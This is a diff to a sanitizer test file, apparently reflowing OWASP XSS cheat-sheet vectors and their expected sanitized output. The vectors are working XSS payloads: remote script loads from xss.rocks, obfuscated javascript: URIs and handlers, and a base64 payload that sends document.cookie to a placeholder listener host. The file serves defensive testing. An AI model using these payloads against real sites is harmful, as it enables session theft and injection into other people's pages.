@@ -140,24 +140,48 @@ function settles(text: str) -> bool
 test "OWASP: the cheat sheet's fenced vectors, as published, 112"
     vectors = [
         Vector(text: "<SCRIPT SRC=https://example.com/xss-test.js></SCRIPT>", ugc: "")
-        Vector(text: "javascript:/*--></title></style></textarea></script></xmp>\n<svg/onload='+/\"`/+/onmouseover=1/+/[*/[]/+alert(42);//'>", ugc: "javascript:/*--&gt;\n")
+        Vector(
+            text: "javascript:/*--></title></style></textarea></script></xmp>\n<svg/onload='+/\"`/+/onmouseover=1/+/[*/[]/+alert(42);//'>",
+            ugc: "javascript:/*--&gt;\n"
+        )
         Vector(text: "\\<a onmouseover=\"alert(document.cookie)\"\\>xxs link\\</a\\>", ugc: "\\<a>xxs link\\</a>")
         Vector(text: "\\<a onmouseover=alert(document.cookie)\\>xxs link\\</a\\>", ugc: "\\<a>xxs link\\</a>")
         Vector(text: "<IMG \"\"\"><SCRIPT>alert(\"XSS\")</SCRIPT>\"\\>", ugc: "\"\\&gt;")
-        Vector(text: "<a href=\"javascript:alert(String.fromCharCode(88,83,83))\">Click Me!</a>", ugc: "<a>Click Me!</a>")
+        Vector(
+            text: "<a href=\"javascript:alert(String.fromCharCode(88,83,83))\">Click Me!</a>",
+            ugc: "<a>Click Me!</a>"
+        )
         Vector(text: "<IMG SRC=# onmouseover=\"alert('xxs')\">", ugc: "<img src=\"#\">")
-        Vector(text: "<IMG SRC= onmouseover=\"alert('xxs')\">", ugc: "<img src=\"onmouseover=&quot;alert('xxs')&quot;\">")
+        Vector(
+            text: "<IMG SRC= onmouseover=\"alert('xxs')\">",
+            ugc: "<img src=\"onmouseover=&quot;alert('xxs')&quot;\">"
+        )
         Vector(text: "<IMG onmouseover=\"alert('xxs')\">", ugc: "<img>")
         Vector(text: "<IMG SRC=/ onerror=\"alert(String.fromCharCode(88,83,83))\"></img>", ugc: "<img src=\"/\">")
-        Vector(text: "<img src=x onerror=\"&#0000106&#0000097&#0000118&#0000097&#0000115&#0000099&#0000114&#0000105&#0000112&#0000116&#0000058&#0000097&#0000108&#0000101&#0000114&#0000116&#0000040&#0000039&#0000088&#0000083&#0000083&#0000039&#0000041\">", ugc: "<img src=\"x\">")
-        Vector(text: "\n <a href=\"&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#39;&#88;&#83;&#83;&#39;&#41;\">Click Me!</a>", ugc: "\n <a>Click Me!</a>")
-        Vector(text: "<a href=\"&#0000106&#0000097&#0000118&#0000097&#0000115&#0000099&#0000114&#0000105&#0000112&#0000116&#0000058&#0000097&#0000108&#0000101&#0000114&#0000116&#0000040&#0000039&#0000088&#0000083&#0000083&#0000039&#0000041\">Click Me</a>", ugc: "<a>Click Me</a>")
-        Vector(text: "<a href=\"&#x6A&#x61&#x76&#x61&#x73&#x63&#x72&#x69&#x70&#x74&#x3A&#x61&#x6C&#x65&#x72&#x74&#x28&#x27&#x58&#x53&#x53&#x27&#x29\">Click Me</a>", ugc: "<a>Click Me</a>")
+        Vector(
+            text: "<img src=x onerror=\"&#0000106&#0000097&#0000118&#0000097&#0000115&#0000099&#0000114&#0000105&#0000112&#0000116&#0000058&#0000097&#0000108&#0000101&#0000114&#0000116&#0000040&#0000039&#0000088&#0000083&#0000083&#0000039&#0000041\">",
+            ugc: "<img src=\"x\">"
+        )
+        Vector(
+            text: "\n <a href=\"&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#39;&#88;&#83;&#83;&#39;&#41;\">Click Me!</a>",
+            ugc: "\n <a>Click Me!</a>"
+        )
+        Vector(
+            text: "<a href=\"&#0000106&#0000097&#0000118&#0000097&#0000115&#0000099&#0000114&#0000105&#0000112&#0000116&#0000058&#0000097&#0000108&#0000101&#0000114&#0000116&#0000040&#0000039&#0000088&#0000083&#0000083&#0000039&#0000041\">Click Me</a>",
+            ugc: "<a>Click Me</a>"
+        )
+        Vector(
+            text: "<a href=\"&#x6A&#x61&#x76&#x61&#x73&#x63&#x72&#x69&#x70&#x74&#x3A&#x61&#x6C&#x65&#x72&#x74&#x28&#x27&#x58&#x53&#x53&#x27&#x29\">Click Me</a>",
+            ugc: "<a>Click Me</a>"
+        )
         Vector(text: " <a href=\"jav\tascript:alert('XSS');\">Click Me</a>", ugc: " <a>Click Me</a>")
         Vector(text: " <a href=\"jav&#x09;ascript:alert('XSS');\">Click Me</a>", ugc: " <a>Click Me</a>")
         Vector(text: "<a href=\"jav&#x0A;ascript:alert('XSS');\">Click Me</a>", ugc: "<a>Click Me</a>")
         Vector(text: "<a href=\"jav&#x0D;ascript:alert('XSS');\">Click Me</a>", ugc: "<a>Click Me</a>")
-        Vector(text: "perl -e 'print \"<IMG SRC=java\\0script:alert(\\\"XSS\\\")>\";' > out", ugc: "perl&nbsp;-e&nbsp;'print&nbsp;\"<img>\";'&nbsp;&gt;&nbsp;out")
+        Vector(
+            text: "perl -e 'print \"<IMG SRC=java\\0script:alert(\\\"XSS\\\")>\";' > out",
+            ugc: "perl&nbsp;-e&nbsp;'print&nbsp;\"<img>\";'&nbsp;&gt;&nbsp;out"
+        )
         Vector(text: "<a href=\" &#14;  javascript:alert('XSS');\">Click Me</a>", ugc: "<a>Click Me</a>")
         Vector(text: "<SCRIPT/XSS SRC=\"http://xss.rocks/xss.js\"></SCRIPT>", ugc: "")
         Vector(text: "<BODY onload!#$%&()*~+-_.,:;?@[/|\\]^`=alert(\"XSS\")>", ugc: "")
@@ -173,10 +197,16 @@ test "OWASP: the cheat sheet's fenced vectors, as published, 112"
         Vector(text: "<BODY BACKGROUND=\"javascript:alert('XSS')\">", ugc: "")
         Vector(text: "<IMG DYNSRC=\"javascript:alert('XSS')\">", ugc: "")
         Vector(text: "<IMG LOWSRC=\"javascript:alert('XSS')\">", ugc: "")
-        Vector(text: "<STYLE>li {list-style-image: url(\"javascript:alert('XSS')\");}</STYLE><UL><LI>XSS</br>", ugc: "<ul><li>XSS<br></li></ul>")
+        Vector(
+            text: "<STYLE>li {list-style-image: url(\"javascript:alert('XSS')\");}</STYLE><UL><LI>XSS</br>",
+            ugc: "<ul><li>XSS<br></li></ul>"
+        )
         Vector(text: "<IMG SRC='vbscript:msgbox(\"XSS\")'>", ugc: "")
         Vector(text: "<svg/onload=alert('XSS')>", ugc: "")
-        Vector(text: "Set.constructor`alert\\x28document.domain\\x29", ugc: "Set.constructor`alert\\x28document.domain\\x29")
+        Vector(
+            text: "Set.constructor`alert\\x28document.domain\\x29",
+            ugc: "Set.constructor`alert\\x28document.domain\\x29"
+        )
         Vector(text: "<BODY ONLOAD=alert('XSS')>", ugc: "")
         Vector(text: "<BGSOUND SRC=\"javascript:alert('XSS');\">", ugc: "")
         Vector(text: "<BR SIZE=\"&{alert('XSS')}\">", ugc: "")
@@ -186,14 +216,26 @@ test "OWASP: the cheat sheet's fenced vectors, as published, 112"
         Vector(text: "<STYLE>BODY{-moz-binding:url(\"http://xss.rocks/xssmoz.xml#xss\")}</STYLE>", ugc: "")
         Vector(text: "<STYLE>@im\\port'\\ja\\vasc\\ript:alert(\"XSS\")';</STYLE>", ugc: "")
         Vector(text: "<IMG STYLE=\"xss:expr/*XSS*/ession(alert('XSS'))\">", ugc: "")
-        Vector(text: "exp/*<A STYLE='no\\xss:noxss(\"*//*\");\nxss:ex/*XSS*//*/*/pression(alert(\"XSS\"))'>", ugc: "exp/*")
-        Vector(text: "<STYLE>.XSS{background-image:url(\"javascript:alert('XSS')\");}</STYLE><A CLASS=XSS></A>", ugc: "")
-        Vector(text: "<STYLE type=\"text/css\">BODY{background:url(\"javascript:alert('XSS')\")}</STYLE>\n<STYLE type=\"text/css\">BODY{background:url(\"<javascript:alert>('XSS')\")}</STYLE>", ugc: "BODY{background:url(\"javascript:alert('XSS')\")}\n")
+        Vector(
+            text: "exp/*<A STYLE='no\\xss:noxss(\"*//*\");\nxss:ex/*XSS*//*/*/pression(alert(\"XSS\"))'>",
+            ugc: "exp/*"
+        )
+        Vector(
+            text: "<STYLE>.XSS{background-image:url(\"javascript:alert('XSS')\");}</STYLE><A CLASS=XSS></A>",
+            ugc: ""
+        )
+        Vector(
+            text: "<STYLE type=\"text/css\">BODY{background:url(\"javascript:alert('XSS')\")}</STYLE>\n<STYLE type=\"text/css\">BODY{background:url(\"<javascript:alert>('XSS')\")}</STYLE>",
+            ugc: "BODY{background:url(\"javascript:alert('XSS')\")}\n"
+        )
         Vector(text: "<XSS STYLE=\"xss:expression(alert('XSS'))\">", ugc: "")
         Vector(text: "<XSS STYLE=\"behavior: url(xss.htc);\">", ugc: "")
         Vector(text: "¼script¾alert(¢XSS¢)¼/script¾", ugc: "¼script¾alert(¢XSS¢)¼/script¾")
         Vector(text: "<META HTTP-EQUIV=\"refresh\" CONTENT=\"0;url=javascript:alert('XSS');\">", ugc: "")
-        Vector(text: "<META HTTP-EQUIV=\"refresh\" CONTENT=\"0;url=data:text/html base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K\">", ugc: "")
+        Vector(
+            text: "<META HTTP-EQUIV=\"refresh\" CONTENT=\"0;url=data:text/html base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K\">",
+            ugc: ""
+        )
         Vector(text: "<META HTTP-EQUIV=\"refresh\" CONTENT=\"0; URL=http://;URL=javascript:alert('XSS');\">", ugc: "")
         Vector(text: "<IFRAME SRC=\"javascript:alert('XSS');\"></IFRAME>", ugc: "")
         Vector(text: "<IFRAME SRC=# onmouseover=\"alert(document.cookie)\"></IFRAME>", ugc: "")
@@ -201,51 +243,120 @@ test "OWASP: the cheat sheet's fenced vectors, as published, 112"
         Vector(text: "<TABLE BACKGROUND=\"javascript:alert('XSS')\">", ugc: "")
         Vector(text: "<TABLE><TD BACKGROUND=\"javascript:alert('XSS')\">", ugc: "<table></table>")
         Vector(text: "<DIV STYLE=\"background-image: url(javascript:alert('XSS'))\">", ugc: "")
-        Vector(text: "<DIV STYLE=\"background-image:\\0075\\0072\\006C\\0028'\\006a\\0061\\0076\\0061\\0073\\0063\\0072\\0069\\0070\\0074\\003a\\0061\\006c\\0065\\0072\\0074\\0028.1027\\0058.1053\\0053\\0027\\0029'\\0029\">", ugc: "")
+        Vector(
+            text: "<DIV STYLE=\"background-image:\\0075\\0072\\006C\\0028'\\006a\\0061\\0076\\0061\\0073\\0063\\0072\\0069\\0070\\0074\\003a\\0061\\006c\\0065\\0072\\0074\\0028.1027\\0058.1053\\0053\\0027\\0029'\\0029\">",
+            ugc: ""
+        )
         Vector(text: "<DIV STYLE=\"background-image: url(\u{1}javascript:alert('XSS'))\">", ugc: "")
         Vector(text: "<DIV STYLE=\"width: expression(alert('XSS'));\">", ugc: "")
         Vector(text: "<!--[if gte IE 4]>\n<SCRIPT>alert('XSS');</SCRIPT>\n<![endif]-->", ugc: "")
         Vector(text: "<BASE HREF=\"javascript:alert('XSS');//\">", ugc: "")
         Vector(text: "<OBJECT TYPE=\"text/x-scriptlet\" DATA=\"http://xss.rocks/scriptlet.html\"></OBJECT>", ugc: "")
-        Vector(text: "<EMBED SRC=\"data:image/svg+xml;base64,PHN2ZyB4bWxuczpzdmc9Imh0dH A6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiB4bWxucz0iaHR0cDovL3d3dy53My5vcmcv MjAwMC9zdmciIHhtbG5zOnhsaW5rPSJodHRwOi8vd3d3LnczLm9yZy8xOTk5L3hs aW5rIiB2ZXJzaW9uPSIxLjAiIHg9IjAiIHk9IjAiIHdpZHRoPSIxOTQiIGhlaWdodD0iMjAw IiBpZD0ieHNzIj48c2NyaXB0IHR5cGU9InRleHQvZWNtYXNjcmlwdCI+YWxlcnQoIlh TUyIpOzwvc2NyaXB0Pjwvc3ZnPg==\" type=\"image/svg+xml\" AllowScriptAccess=\"always\"></EMBED>", ugc: "")
-        Vector(text: "<XML ID=\"xss\"><I><B><IMG SRC=\"javas<!-- -->cript:alert('XSS')\"></B></I></XML>\n<SPAN DATASRC=\"#xss\" DATAFLD=\"B\" DATAFORMATAS=\"HTML\"></SPAN>", ugc: "<i><b>cript:alert('XSS')\"&gt;</b></i>\n")
-        Vector(text: "<XML SRC=\"xsstest.xml\" ID=I></XML>\n<SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML></SPAN>", ugc: "\n")
-        Vector(text: "<HTML><BODY>\n<?xml:namespace prefix=\"t\" ns=\"urn:schemas-microsoft-com:time\">\n<?import namespace=\"t\" implementation=\"#default#time2\">\n<t:set attributeName=\"innerHTML\" to=\"XSS<SCRIPT DEFER>alert(\"XSS\")</SCRIPT>\">\n</BODY></HTML>", ugc: "\n\n\nalert(\"XSS\")\"&gt;\n")
+        Vector(
+            text: "<EMBED SRC=\"data:image/svg+xml;base64,PHN2ZyB4bWxuczpzdmc9Imh0dH A6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiB4bWxucz0iaHR0cDovL3d3dy53My5vcmcv MjAwMC9zdmciIHhtbG5zOnhsaW5rPSJodHRwOi8vd3d3LnczLm9yZy8xOTk5L3hs aW5rIiB2ZXJzaW9uPSIxLjAiIHg9IjAiIHk9IjAiIHdpZHRoPSIxOTQiIGhlaWdodD0iMjAw IiBpZD0ieHNzIj48c2NyaXB0IHR5cGU9InRleHQvZWNtYXNjcmlwdCI+YWxlcnQoIlh TUyIpOzwvc2NyaXB0Pjwvc3ZnPg==\" type=\"image/svg+xml\" AllowScriptAccess=\"always\"></EMBED>",
+            ugc: ""
+        )
+        Vector(
+            text: "<XML ID=\"xss\"><I><B><IMG SRC=\"javas<!-- -->cript:alert('XSS')\"></B></I></XML>\n<SPAN DATASRC=\"#xss\" DATAFLD=\"B\" DATAFORMATAS=\"HTML\"></SPAN>",
+            ugc: "<i><b>cript:alert('XSS')\"&gt;</b></i>\n"
+        )
+        Vector(
+            text: "<XML SRC=\"xsstest.xml\" ID=I></XML>\n<SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML></SPAN>",
+            ugc: "\n"
+        )
+        Vector(
+            text: "<HTML><BODY>\n<?xml:namespace prefix=\"t\" ns=\"urn:schemas-microsoft-com:time\">\n<?import namespace=\"t\" implementation=\"#default#time2\">\n<t:set attributeName=\"innerHTML\" to=\"XSS<SCRIPT DEFER>alert(\"XSS\")</SCRIPT>\">\n</BODY></HTML>",
+            ugc: "\n\n\nalert(\"XSS\")\"&gt;\n"
+        )
         Vector(text: "<SCRIPT SRC=\"http://xss.rocks/xss.jpg\"></SCRIPT>", ugc: "")
-        Vector(text: "<!--#exec cmd=\"/bin/echo '<SCR'\"--><!--#exec cmd=\"/bin/echo 'IPT SRC=http://xss.rocks/xss.js></SCRIPT>'\"-->", ugc: "")
+        Vector(
+            text: "<!--#exec cmd=\"/bin/echo '<SCR'\"--><!--#exec cmd=\"/bin/echo 'IPT SRC=http://xss.rocks/xss.js></SCRIPT>'\"-->",
+            ugc: ""
+        )
         Vector(text: "<? echo('<SCR)';\necho('IPT>alert(\"XSS\")</SCRIPT>'); ?>", ugc: "alert(\"XSS\")');&nbsp;?&gt;")
-        Vector(text: "<IMG SRC=\"http://www.thesiteyouareon.com/somecommand.php?somevariables=maliciouscode\">", ugc: "")
-        Vector(text: "Redirect 302 /a.jpg http://victimsite.com/admin.asp&deleteuser", ugc: "Redirect&nbsp;302&nbsp;/a.jpg&nbsp;http://victimsite.com/admin.asp&amp;deleteuser")
-        Vector(text: "<META HTTP-EQUIV=\"Set-Cookie\" Content=\"USERID=<SCRIPT>alert('XSS')</SCRIPT>\">", ugc: "alert('XSS')\"&gt;")
-        Vector(text: "<SCRIPT a=\">\" SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ugc: "\"&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;")
-        Vector(text: "<SCRIPT =\">\" SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ugc: "\"&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;")
-        Vector(text: "<SCRIPT a=\">\" '' SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ugc: "\"&nbsp;''&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;")
-        Vector(text: "<SCRIPT \"a='>'\" SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ugc: "'\"&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;")
-        Vector(text: "<SCRIPT a=`>` SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ugc: "`&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;")
-        Vector(text: "<SCRIPT a=\">'>\" SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ugc: "'&gt;\"&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;")
-        Vector(text: "<SCRIPT>document.write(\"<SCRI\");</SCRIPT>PT SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ugc: "PT&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;")
+        Vector(
+            text: "<IMG SRC=\"http://www.thesiteyouareon.com/somecommand.php?somevariables=maliciouscode\">",
+            ugc: ""
+        )
+        Vector(
+            text: "Redirect 302 /a.jpg http://victimsite.com/admin.asp&deleteuser",
+            ugc: "Redirect&nbsp;302&nbsp;/a.jpg&nbsp;http://victimsite.com/admin.asp&amp;deleteuser"
+        )
+        Vector(
+            text: "<META HTTP-EQUIV=\"Set-Cookie\" Content=\"USERID=<SCRIPT>alert('XSS')</SCRIPT>\">",
+            ugc: "alert('XSS')\"&gt;"
+        )
+        Vector(
+            text: "<SCRIPT a=\">\" SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>",
+            ugc: "\"&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;"
+        )
+        Vector(
+            text: "<SCRIPT =\">\" SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>",
+            ugc: "\"&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;"
+        )
+        Vector(
+            text: "<SCRIPT a=\">\" '' SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>",
+            ugc: "\"&nbsp;''&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;"
+        )
+        Vector(
+            text: "<SCRIPT \"a='>'\" SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>",
+            ugc: "'\"&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;"
+        )
+        Vector(
+            text: "<SCRIPT a=`>` SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>",
+            ugc: "`&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;"
+        )
+        Vector(
+            text: "<SCRIPT a=\">'>\" SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>",
+            ugc: "'&gt;\"&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;"
+        )
+        Vector(
+            text: "<SCRIPT>document.write(\"<SCRI\");</SCRIPT>PT SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>",
+            ugc: "PT&nbsp;SRC=\"httx://xss.rocks/xss.js\"&gt;"
+        )
         Vector(text: "<A HREF=\"http://66.102.7.147/\">XSS</A>", ugc: "XSS")
         Vector(text: "<A HREF=\"http://%77%77%77%2E%67%6F%6F%67%6C%65%2E%63%6F%6D\">XSS</A>", ugc: "XSS")
         Vector(text: "<A HREF=\"http://1113982867/\">XSS</A>", ugc: "XSS")
         Vector(text: "<A HREF=\"http://0x42.0x0000066.0x7.0x93/\">XSS</A>", ugc: "XSS")
         Vector(text: "<A HREF=\"http://0102.0146.0007.00000223/\">XSS</A>", ugc: "XSS")
-        Vector(text: "<img onload=\"eval(atob('ZG9jdW1lbnQubG9jYXRpb249Imh0dHA6Ly9saXN0ZXJuSVAvIitkb2N1bWVudC5jb29raWU='))\">", ugc: "")
+        Vector(
+            text: "<img onload=\"eval(atob('ZG9jdW1lbnQubG9jYXRpb249Imh0dHA6Ly9saXN0ZXJuSVAvIitkb2N1bWVudC5jb29raWU='))\">",
+            ugc: ""
+        )
         Vector(text: "<A HREF=\"h\ntt  p://6\t6.000146.0x7.147/\">XSS</A>", ugc: "XSS")
         Vector(text: "<A HREF=\"//www.google.com/\">XSS</A>", ugc: "XSS")
         Vector(text: "<A HREF=\"http://google.com/\">XSS</A>", ugc: "XSS")
         Vector(text: "<A HREF=\"http://www.google.com./\">XSS</A>", ugc: "XSS")
         Vector(text: "<A HREF=\"javascript:document.location='http://www.google.com/'\">XSS</A>", ugc: "XSS")
         Vector(text: "<A HREF=\"http://www.google.com/ogle.com/\">XSS</A>", ugc: "XSS")
-        Vector(text: "a href=\"/Share?content_type=1&title=<%=Encode.forHtmlAttribute(untrusted content title)%>\">Share</a>", ugc: "a href=\"/Share?content_type=1&amp;title=&lt;%=Encode.forHtmlAttribute(untrusted content title)%&gt;\"&gt;Share")
-        Vector(text: "<script>\nvar contentType = <%=Request.getParameter(\"content_type\")%>;\nvar title = \"<%=Encode.forJavaScript(request.getParameter(\"title\"))%>\";\n...\n//some user agreement and sending to server logic might be here\n...\n</script>", ugc: "")
-        Vector(text: "<a href=\"/share?content_type=1&title=This is a regular title&amp;content_type=1;alert(1)\">Share</a>", ugc: "<a href=\"/share?content_type=1&amp;title=This is a regular title&amp;content_type=1;alert(1)\" rel=\"nofollow\">Share</a>")
-        Vector(text: "<script>\nvar contentType = 1; alert(1);\nvar title = \"This is a regular title\";\n…\n//some user agreement and sending to server logic might be here\n…\n</script>", ugc: "")
+        Vector(
+            text: "a href=\"/Share?content_type=1&title=<%=Encode.forHtmlAttribute(untrusted content title)%>\">Share</a>",
+            ugc: "a href=\"/Share?content_type=1&amp;title=&lt;%=Encode.forHtmlAttribute(untrusted content title)%&gt;\"&gt;Share"
+        )
+        Vector(
+            text: "<script>\nvar contentType = <%=Request.getParameter(\"content_type\")%>;\nvar title = \"<%=Encode.forJavaScript(request.getParameter(\"title\"))%>\";\n...\n//some user agreement and sending to server logic might be here\n...\n</script>",
+            ugc: ""
+        )
+        Vector(
+            text: "<a href=\"/share?content_type=1&title=This is a regular title&amp;content_type=1;alert(1)\">Share</a>",
+            ugc: "<a href=\"/share?content_type=1&amp;title=This is a regular title&amp;content_type=1;alert(1)\" rel=\"nofollow\">Share</a>"
+        )
+        Vector(
+            text: "<script>\nvar contentType = 1; alert(1);\nvar title = \"This is a regular title\";\n…\n//some user agreement and sending to server logic might be here\n…\n</script>",
+            ugc: ""
+        )
         Vector(text: "<script> ... setTimeout(\\\\\"writetitle()\\\\\",$\\_GET\\[xss\\]) ... </script>", ugc: "")
         Vector(text: "/?xss=500); alert(document.cookie);//", ugc: "/?xss=500);&nbsp;alert(document.cookie);//")
         Vector(text: "<script> ... eval($\\_GET\\[xss\\]); ... </script>", ugc: "")
         Vector(text: "/?xss=document.cookie", ugc: "/?xss=document.cookie")
-        Vector(text: "...\nheader('Location: '.$_GET['param']);\n...", ugc: "...\nheader('Location:&nbsp;'.$_GET['param']);\n...")
-        Vector(text: "...\nheader('Refresh: 0; URL='.$_GET['param']);\n...", ugc: "...\nheader('Refresh:&nbsp;0;&nbsp;URL='.$_GET['param']);\n...")
+        Vector(
+            text: "...\nheader('Location: '.$_GET['param']);\n...",
+            ugc: "...\nheader('Location:&nbsp;'.$_GET['param']);\n..."
+        )
+        Vector(
+            text: "...\nheader('Refresh: 0; URL='.$_GET['param']);\n...",
+            ugc: "...\nheader('Refresh:&nbsp;0;&nbsp;URL='.$_GET['param']);\n..."
+        )
         Vector(text: "/?param=<javascript:alert(document.cookie>)", ugc: "/?param=)")
         Vector(text: "/?param=<data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4=", ugc: "/?param=")
         Vector(text: "<svg><script xlink:href=data&colon;,window.open('https://www.google.com/')></script", ugc: "")
@@ -259,7 +370,10 @@ test "OWASP: the cheat sheet's fenced vectors, as published, 112"
 test "OWASP: the cheat sheet's fenced vectors, their no-break spaces read as spaces, 68"
     vectors = [
         Vector(text: "<IMG \"\"\"><SCRIPT>alert(\"XSS\")</SCRIPT>\"\\>", ugc: "<img>\"\\&gt;")
-        Vector(text: "perl -e 'print \"<IMG SRC=java\\0script:alert(\\\"XSS\\\")>\";' > out", ugc: "perl -e 'print \"<img>\";' &gt; out")
+        Vector(
+            text: "perl -e 'print \"<IMG SRC=java\\0script:alert(\\\"XSS\\\")>\";' > out",
+            ugc: "perl -e 'print \"<img>\";' &gt; out"
+        )
         Vector(text: "<SCRIPT/XSS SRC=\"http://xss.rocks/xss.js\"></SCRIPT>", ugc: "")
         Vector(text: "<BODY onload!#$%&()*~+-_.,:;?@[/|\\]^`=alert(\"XSS\")>", ugc: "")
         Vector(text: "<SCRIPT SRC=http://xss.rocks/xss.js?< B >", ugc: "")
@@ -269,40 +383,82 @@ test "OWASP: the cheat sheet's fenced vectors, their no-break spaces read as spa
         Vector(text: "<BODY BACKGROUND=\"javascript:alert('XSS')\">", ugc: "")
         Vector(text: "<IMG DYNSRC=\"javascript:alert('XSS')\">", ugc: "<img>")
         Vector(text: "<IMG LOWSRC=\"javascript:alert('XSS')\">", ugc: "<img>")
-        Vector(text: "<STYLE>li {list-style-image: url(\"javascript:alert('XSS')\");}</STYLE><UL><LI>XSS</br>", ugc: "<ul><li>XSS<br></li></ul>")
+        Vector(
+            text: "<STYLE>li {list-style-image: url(\"javascript:alert('XSS')\");}</STYLE><UL><LI>XSS</br>",
+            ugc: "<ul><li>XSS<br></li></ul>"
+        )
         Vector(text: "<IMG SRC='vbscript:msgbox(\"XSS\")'>", ugc: "<img>")
         Vector(text: "<BODY ONLOAD=alert('XSS')>", ugc: "")
         Vector(text: "<BR SIZE=\"&{alert('XSS')}\">", ugc: "<br>")
         Vector(text: "<LINK REL=\"stylesheet\" HREF=\"http://xss.rocks/xss.css\">", ugc: "")
         Vector(text: "<IMG STYLE=\"xss:expr/*XSS*/ession(alert('XSS'))\">", ugc: "<img>")
-        Vector(text: "exp/*<A STYLE='no\\xss:noxss(\"*//*\");\nxss:ex/*XSS*//*/*/pression(alert(\"XSS\"))'>", ugc: "exp/*<a></a>")
-        Vector(text: "<STYLE>.XSS{background-image:url(\"javascript:alert('XSS')\");}</STYLE><A CLASS=XSS></A>", ugc: "<a></a>")
-        Vector(text: "<STYLE type=\"text/css\">BODY{background:url(\"javascript:alert('XSS')\")}</STYLE>\n<STYLE type=\"text/css\">BODY{background:url(\"<javascript:alert>('XSS')\")}</STYLE>", ugc: "\n")
+        Vector(
+            text: "exp/*<A STYLE='no\\xss:noxss(\"*//*\");\nxss:ex/*XSS*//*/*/pression(alert(\"XSS\"))'>",
+            ugc: "exp/*<a></a>"
+        )
+        Vector(
+            text: "<STYLE>.XSS{background-image:url(\"javascript:alert('XSS')\");}</STYLE><A CLASS=XSS></A>",
+            ugc: "<a></a>"
+        )
+        Vector(
+            text: "<STYLE type=\"text/css\">BODY{background:url(\"javascript:alert('XSS')\")}</STYLE>\n<STYLE type=\"text/css\">BODY{background:url(\"<javascript:alert>('XSS')\")}</STYLE>",
+            ugc: "\n"
+        )
         Vector(text: "<XSS STYLE=\"xss:expression(alert('XSS'))\">", ugc: "")
         Vector(text: "<META HTTP-EQUIV=\"refresh\" CONTENT=\"0;url=javascript:alert('XSS');\">", ugc: "")
-        Vector(text: "<META HTTP-EQUIV=\"refresh\" CONTENT=\"0;url=data:text/html base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K\">", ugc: "")
+        Vector(
+            text: "<META HTTP-EQUIV=\"refresh\" CONTENT=\"0;url=data:text/html base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K\">",
+            ugc: ""
+        )
         Vector(text: "<META HTTP-EQUIV=\"refresh\" CONTENT=\"0; URL=http://;URL=javascript:alert('XSS');\">", ugc: "")
         Vector(text: "<IFRAME SRC=\"javascript:alert('XSS');\"></IFRAME>", ugc: "")
         Vector(text: "<IFRAME SRC=# onmouseover=\"alert(document.cookie)\"></IFRAME>", ugc: "")
         Vector(text: "<FRAMESET><FRAME SRC=\"javascript:alert('XSS');\"></FRAMESET>", ugc: "")
         Vector(text: "<TABLE BACKGROUND=\"javascript:alert('XSS')\">", ugc: "<table></table>")
-        Vector(text: "<TABLE><TD BACKGROUND=\"javascript:alert('XSS')\">", ugc: "<table><tbody><tr><td></td></tr></tbody></table>")
+        Vector(
+            text: "<TABLE><TD BACKGROUND=\"javascript:alert('XSS')\">",
+            ugc: "<table><tbody><tr><td></td></tr></tbody></table>"
+        )
         Vector(text: "<DIV STYLE=\"background-image: url(javascript:alert('XSS'))\">", ugc: "<div></div>")
-        Vector(text: "<DIV STYLE=\"background-image:\\0075\\0072\\006C\\0028'\\006a\\0061\\0076\\0061\\0073\\0063\\0072\\0069\\0070\\0074\\003a\\0061\\006c\\0065\\0072\\0074\\0028.1027\\0058.1053\\0053\\0027\\0029'\\0029\">", ugc: "<div></div>")
+        Vector(
+            text: "<DIV STYLE=\"background-image:\\0075\\0072\\006C\\0028'\\006a\\0061\\0076\\0061\\0073\\0063\\0072\\0069\\0070\\0074\\003a\\0061\\006c\\0065\\0072\\0074\\0028.1027\\0058.1053\\0053\\0027\\0029'\\0029\">",
+            ugc: "<div></div>"
+        )
         Vector(text: "<DIV STYLE=\"background-image: url(\u{1}javascript:alert('XSS'))\">", ugc: "<div></div>")
         Vector(text: "<DIV STYLE=\"width: expression(alert('XSS'));\">", ugc: "<div></div>")
         Vector(text: "<!--[if gte IE 4]>\n<SCRIPT>alert('XSS');</SCRIPT>\n<![endif]-->", ugc: "")
         Vector(text: "<BASE HREF=\"javascript:alert('XSS');//\">", ugc: "")
